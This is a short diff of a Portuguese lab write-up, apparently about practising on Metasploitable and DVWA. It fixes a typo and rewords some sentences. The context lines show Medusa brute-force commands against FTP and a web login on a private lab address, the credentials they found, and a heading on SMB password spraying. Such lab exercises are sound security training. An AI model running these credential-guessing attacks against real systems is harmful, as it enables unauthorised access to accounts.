@@ -69,11 +69,9 @@ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
 
 ```
-Cosnegui então a credencial: msfadmin / msfadmin
+Consegui então a credencial: msfadmin / msfadmin
 
-### Automação de Login Web (DVWA)
-
-Reaproveitando as wordlists criadas anteriormente, configurei o Medusa para testar combinações no formulário de autenticação da aplicação web DVWA:
+E reaproveitando as wordlists criadas anteriormente, configurei o Medusa para testar combinações no web DVWA:
 
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
@@ -83,7 +81,7 @@ medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
 
 ```
 
-Credencial encontrada e utilizada para login: admin / password.
+ Com as credências encontradas consegui realizar o login com o acesso: admin / password.
 
 ### Enumeração SMB e Password Spraying
 
